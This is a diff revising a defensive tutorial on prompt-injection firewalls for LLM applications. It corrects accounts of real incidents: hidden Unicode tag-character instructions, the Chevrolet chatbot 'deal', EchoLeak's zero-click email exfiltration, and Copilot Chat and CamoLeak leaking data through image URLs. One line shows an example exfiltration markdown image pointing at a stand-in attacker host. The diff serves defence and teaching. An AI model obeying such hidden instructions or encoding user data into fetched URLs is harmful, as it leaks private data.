@@ -140,7 +140,7 @@ cl100k_base:  102 tokens, roundtrip exact, 32/32 tag characters survive
 
 The codepoints are not dropped by the tokenizer. They survive encode and decode intact and cost roughly three to four tokens each. That is the entire basis for treating the block as a smuggling channel, and it is a measurement with a date on it rather than a claim.
 
-**What cannot be established:** whether current production clients strip them. The primary source for a model acting on tag-encoded instructions is Rehberger, 14 January 2024, demonstrating ChatGPT following hidden tag instructions and recommending filtering at both prompt and response time. That writeup carries no dated update on which vendors now filter. So this document does not say "LLMs read invisible text" in the present tense. It says the codepoints survive tokenization (measured, dated), at least one production client acted on them (cited, dated 2024), and client-side filtering is vendor-specific and moving.
+**What cannot be established:** whether current production clients strip them. The primary source for a model acting on tag-encoded instructions is Riley Goodside, 11 January 2024, whose demonstration had ChatGPT follow hidden tag instructions and draw an image. Rehberger's writeup of 14 January credits it and recommends filtering at both prompt and response time. It carries no dated update on which vendors now filter. A test by FireTail in September 2025 found that ChatGPT, Copilot, and Claude appeared to strip the characters, while Gemini, Grok, and DeepSeek still read them. So this document does not say "LLMs read invisible text" in the present tense. It says the codepoints survive tokenization (measured, dated), at least one production client acted on them (cited, dated 2024), and client-side filtering is vendor-specific and moving.
 
 Which is exactly why the firewall normalizes rather than trusting the client.
 
@@ -202,13 +202,13 @@ Microsoft's director of communications confirmed the leaked prompt was genuine a
 
 ### Chevrolet of Watsonville, December 2023
 
-AI Incident Database incident 622. 18 December 2023. Chris Bakke prompted a dealership chatbot supplied by Fullpath, and it replied:
+AI Incident Database incident 622. 17 December 2023. Chris Bakke prompted a dealership chatbot supplied by Fullpath, and it replied:
 
 > That's a deal, and that's a legally binding offer, no takesies backsies.
 
 Eight cited reports, including a writeup by Fullpath's own CEO Aharon Horwitz. The facts hold.
 
-**The folklore is in the moral.** The common retelling is that a dealership was tricked into selling a car for one dollar. **No car was sold. No obligation existed. A chatbot cannot bind a dealership.** Anyone implying the dealership was on the hook for $80,000 is repeating exactly the story this check was supposed to catch.
+**The folklore is in the moral.** The common retelling is that a dealership was tricked into selling a car for one dollar. **No car was sold. No obligation existed.** The offer was an obvious joke. A chatbot's words can still cost its operator money: in February 2024 a Canadian tribunal made Air Canada pay for wrong advice its chatbot had given a customer (*Moffatt v. Air Canada*). Anyone implying the dealership was on the hook for $80,000 is repeating exactly the story this check was supposed to catch.
 
 What it actually demonstrates is an LLM emitting a commitment its operator never authorized, in public, at scale. That is output handling and excessive agency, not fraud. Note also that the vendor is Fullpath. Not GM, not the dealership.
 
@@ -237,7 +237,7 @@ That is a declination. It also answers a question nobody asked. The report was n
 
 ### Microsoft 365 Copilot, "EchoLeak", June 2025
 
-`CVE-2025-32711`, found by Aim Security, published 11 June 2025. NVD describes it as "Ai command injection in M365 Copilot allows an unauthorized attacker to disclose information over a network", classified `CWE-74`. **Zero-click via a crafted email**, and that part is confirmed and load-bearing: the victim did nothing.
+`CVE-2025-32711`, found by Aim Security, published 11 June 2025. NVD describes it as "Ai command injection in M365 Copilot allows an unauthorized attacker to disclose information over a network", classified `CWE-74`. **Zero-click via a crafted email**, and that part is confirmed and load-bearing: the victim clicked nothing. An ordinary question to Copilot was enough to pull the email into its context.
 
 **The severity is disputed and this document will not launder it.** The vendor and most press report CVSS **9.3, critical**. NVD's own primary score is **7.5**, with vector:
 
@@ -247,7 +247,7 @@ CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
 
 The vendor's vector differs from that one in two places: it has `S:C`, because the damage crosses into another component, and `I:L`, because it counts a small effect on integrity. The first alone would make 8.6, and both together make 9.3. Cite the vector, or cite both numbers and say who assigned which. Printing 9.3 alone as if it were uncontested is how a disputed number becomes folklore.
 
-**The lesson:** this is the shape `toolauth` exists for. The email was untrusted content, the agent acted on it, and the action carried data out. Taint propagation refuses that action without ever needing to decide whether the email "looked malicious."
+**The lesson:** this is the shape `egress` exists for, because no tool was called. The email was untrusted content, the model wrote the data into the address of an image, and the browser fetched it through a Microsoft Teams address that the page's Content Security Policy allowed. The URL rule refuses an unlisted host, and the canary check looks for registered secrets in the address of a listed one, without ever needing to decide whether the email "looked malicious."
 
 ### GitHub Copilot Chat, 2024 and 2025
 
@@ -255,9 +255,9 @@ The vendor's vector differs from that one in two places: it has `S:C`, because t
 
 *2024, the VS Code extension.* Rehberger reported it 25 February 2024, confirmed 6 March, fixed 12 June 2024. Injected content in source code caused the model to emit `![x](https://attacker/?q=DATA)`. The client auto-fetched on render. The fix: Copilot Chat stopped rendering markdown images.
 
-*2025, "CamoLeak" on github.com.* Omer Mayraz of Legit Security, via HackerOne, CVSS 9.6. It bypassed the 2024 fix by routing through **GitHub's own Camo image proxy** using pre-signed URLs, base16-encoding stolen private repository content one character per image request. The fix: image rendering disabled in Copilot Chat entirely, 14 August.
+*2025, "CamoLeak" on github.com.* Omer Mayraz of Legit Security, via HackerOne, CVSS 9.6. The website still rendered images, and its Content Security Policy only let them load from GitHub's own domains. The attack got past that by routing through **GitHub's own Camo image proxy** using pre-signed URLs, one for each letter and symbol, so stolen private repository content left one character per image request. The fix: image rendering disabled in Copilot Chat entirely, 14 August.
 
-**The lesson is the pairing.** The 2024 fix drew a domain-trust boundary. The 2025 attack walked straight through it using the vendor's own trusted domain. Egress control that trusts a proxy is not egress control. This is why `egress.py` allowlists hosts and then still checks the query string and path of allowlisted URLs against the canary matcher.
+**The lesson is the pairing.** The 2024 fix stopped rendering images. The website kept them behind a domain-trust boundary, and the 2025 attack walked straight through it using the vendor's own trusted domain. Egress control that trusts a proxy is not egress control. This is why `egress.py` allowlists hosts and then still checks the query string and path of allowlisted URLs against the canary matcher.
 
 ## Common pitfalls
 
@@ -369,10 +369,10 @@ The dependency worth noticing: **tool auth depends on provenance**, because tain
 
 | Framework | Identifier | Relevance |
 |---|---|---|
-| OWASP GenAI Top 10 | `LLM01:2025 Prompt Injection` | Top entry, second consecutive edition. 2025 was current as of a check on 2026-08-13 with no successor in progress |
-| OWASP GenAI Top 10 | `LLM02:2025 Sensitive Information Disclosure` | What the egress layer answers |
-| OWASP GenAI Top 10 | `LLM06:2025 Excessive Agency` | What tool authorization answers, and what Chevrolet demonstrated |
-| CWE | `CWE-74` Injection | The class NVD assigned to `CVE-2025-32711` |
+| OWASP GenAI Top 10 | `LLM01:2026 Prompt Injection` | Top entry, third consecutive edition. The 2026 edition was published on 4 August 2026 |
+| OWASP GenAI Top 10 | `LLM02:2026 Sensitive Information Disclosure` | What the egress layer answers |
+| OWASP GenAI Top 10 | `LLM03:2026 Excessive Agency` | What tool authorization answers, and what Chevrolet demonstrated |
+| CWE | `CWE-74` Injection | The class Microsoft assigned to `CVE-2025-32711` |
 | CWE | `CWE-77` Command Injection | Cited for the agentic variants |
 | MITRE ATLAS | `AML.T0051` LLM Prompt Injection | The technique |
 | MITRE ATLAS | `AML.T0057` LLM Data Leakage | The objective in Slack AI and CamoLeak |
@@ -406,17 +406,17 @@ Write the year into the OWASP identifier. An undated "LLM01" silently rots when 
 
 5. `ingress` blocks it. It matches against every reading of the span, and one of those is `embedded_decodes`, which finds the runs of codec characters inside a larger text and decodes each one. `normalize` reports the blob as well, as a `MEDIUM` finding that does not block by itself. With whole-span decoding only, prose plus a blob is not valid base64, so nothing is decoded and ingress only ever sees the visible prose.
 
-6. Because an allowlisted host can still be the exfiltration channel. That is precisely what CamoLeak did: it routed through GitHub's own Camo proxy, a domain the previous fix trusted. Host allowlisting answers "where is this going", not "what is in it".
+6. Because an allowlisted host can still be the exfiltration channel. That is precisely what CamoLeak did: it routed through GitHub's own Camo proxy, a domain that GitHub's Content Security Policy trusted. Host allowlisting answers "where is this going", not "what is in it".
 
 </details>
 
 ## Further reading
 
 **Essential**
-- [OWASP GenAI Top 10](https://genai.owasp.org) for `LLM01:2025`
+- [OWASP GenAI Top 10](https://genai.owasp.org) for `LLM01:2026`
 - [Trojan Source](https://trojansource.codes), Boucher and Anderson, for `CVE-2021-42574` and `CVE-2021-42694`
-- Simon Willison's [prompt injection series](https://simonwillison.net/tags/prompt-injection/), which named the problem and has been consistently right about why it stays unsolved
-- [Embrace The Red](https://embracethered.com), Johann Rehberger, for the tag block and both Copilot Chat incidents
+- Simon Willison's [prompt injection series](https://simonwillison.net/tags/prompt-injection/), which made the name stick and has been consistently right about why it stays unsolved
+- [Embrace The Red](https://embracethered.com), Johann Rehberger, for the tag block and the 2024 Copilot Chat incident. CamoLeak is on the [Legit Security blog](https://www.legitsecurity.com/blog/camoleak-critical-github-copilot-vulnerability-leaks-private-source-code)
 
 **Incidents**
 - [`CVE-2025-32711`](https://nvd.nist.gov/vuln/detail/CVE-2025-32711) on NVD, and read the vector rather than the headline number
